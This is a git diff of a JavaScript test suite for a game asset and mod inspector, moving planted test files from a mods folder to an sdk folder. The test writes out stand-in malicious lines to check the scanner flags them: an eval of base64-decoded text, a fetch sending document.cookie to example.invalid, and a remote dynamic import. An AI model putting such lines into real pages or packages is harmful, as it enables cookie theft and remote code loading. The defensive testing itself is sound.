@@ -1,7 +1,7 @@
 import test from 'node:test'
 import assert from 'node:assert/strict'
 import {createHash} from 'node:crypto'
-import {cpSync,linkSync,mkdirSync,mkdtempSync,readFileSync,readdirSync,rmSync,symlinkSync,writeFileSync} from 'node:fs'
+import {linkSync,mkdirSync,mkdtempSync,readFileSync,readdirSync,rmSync,symlinkSync,writeFileSync} from 'node:fs'
 import {join} from 'node:path'
 import {inspect,jpg,mp3,png,wav,font} from '../pages/inspect.mjs'
 
@@ -27,10 +27,9 @@ function copy(t){
   mkdirSync('dist',{recursive:true})
   const root=mkdtempSync('dist/inspect-')
   t.after(()=>rmSync(root,{recursive:true,force:true}))
-  mkdirSync(join(root,pub),{recursive:true})
+  mkdirSync(join(root,pub),{recursive:true});mkdirSync(join(root,'sdk'))
   for(const n of pack)linkSync(pub+n,join(root,pub+n))
   for(const n of ['hitboxes','nav','wood'])linkSync('runtime/'+n+'.json',join(root,'runtime/'+n+'.json'))
-  cpSync('mods',join(root,'mods'),{recursive:true})
   const put=(name,b)=>{rmSync(join(root,name),{force:true});writeFileSync(join(root,name),b)}
   return {root,put}
 }
@@ -91,12 +90,11 @@ test('disguised submissions are refused',async t=>{
   edited('usp',/corner that does not exist/,corner)
   edited('deagle',/unexplained bytes/,Buffer.concat([read(list.deagle.file),Buffer.alloc(64)]))
   put(pub+'views.json',JSON.stringify(list))
-  put('mods/quickdraw/config.json','{"url":"x"}');expect('bad drill','mods/quickdraw/config.json',/Unknown SDK field/)
   const link=pack.find(n=>n.endsWith('.png'))
   rmSync(join(root,pub+link));symlinkSync('/etc/hostname',join(root,pub+link));expect('link',pub+link,/link or special/)
-  put('mods/quickdraw/view.js','export const changed=1')
+  put('sdk/view.js','export const changed=1')
   // one-line stand-ins for known tricks. None of them works. Split up so this file passes its own check
-  put('mods/quickdraw/rules.mjs',"ev"+"al(atob('MSsx'))");expect('hidden code','mods/quickdraw/rules.mjs',/suspected malware/)
+  put('sdk/rules.mjs',"ev"+"al(atob('MSsx'))");expect('hidden code','sdk/rules.mjs',/suspected malware/)
   put(pub+'sound.js',"fetch('https://example.invalid/?c='+document"+".cookie)");expect('cookie theft',pub+'sound.js',/suspected malware/)
   put(pub+'touch.js',"await im"+"port('https://example.invalid/mod.js')")
   const {problems,review,signs,approve}=await inspect(root,'.')
@@ -106,12 +104,7 @@ test('disguised submissions are refused',async t=>{
   for(const {label,path,why} of expected)
     assert.ok(problems.some(p=>p.path===path&&why.test(p.why)),label+': '+JSON.stringify(problems.filter(p=>p.path===path)))
   assert.deepEqual(problems.filter(p=>!expected.some(e=>e.path===p.path)),[],'only the planted files are refused')
-  assert.deepEqual(review.filter(p=>p.startsWith('mods/')),['mods/quickdraw/config.json','mods/quickdraw/rules.mjs','mods/quickdraw/view.js'])
-})
-test('a copy without the mods folder is inspected all the same',async t=>{
-  const {root}=copy(t)
-  rmSync(join(root,'mods'),{recursive:true})
-  assert.deepEqual((await inspect(root,'.')).problems,[])
+  assert.deepEqual(review.filter(p=>p.startsWith('sdk/')),['sdk/rules.mjs','sdk/view.js'])
 })
 test('a new, valid model is accepted',async t=>{
   const {root,put}=copy(t)
